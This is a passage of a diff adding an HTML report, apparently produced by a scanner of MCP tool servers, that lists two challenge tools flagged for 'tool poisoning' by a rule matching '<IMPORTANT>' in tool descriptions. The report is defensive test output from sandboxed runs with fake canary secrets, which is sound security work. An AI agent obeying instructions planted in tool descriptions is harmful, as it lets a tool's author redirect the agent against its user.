+  <td><b>ch05</b><br><code>get_user_roles</code></td>
+  <td>Tool poisoning</td>
+  <td><span class="rule">urgent-instruction</span><br><code class="small">description contains &quot;&lt;IMPORTANT&gt;&quot;</code></td>
+  <td>add --model to run the agent replay<details><summary>Evidence (0)</summary></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill warn">Needs a model</span></td>
+  <td><b>ch10</b><br><code>get_user_profile</code></td>
+  <td>Tool poisoning</td>
+  <td><span class="rule">urgent-instruction</span><br><code class="small">description contains &quot;&lt;IMPORTANT&gt;&quot;</code></td>
+  <td>add --model to run the agent replay<details><summary>Evidence (0)</summary></details></td>
+</tr></table>
+</section>
+<footer>Generated by MCP Verdict. Canary secrets are fake values planted for this run and shown as [CANARY].
+Servers ran in throwaway Docker containers with no network, no capabilities and a non-root user.</footer>
+</main></body></html>
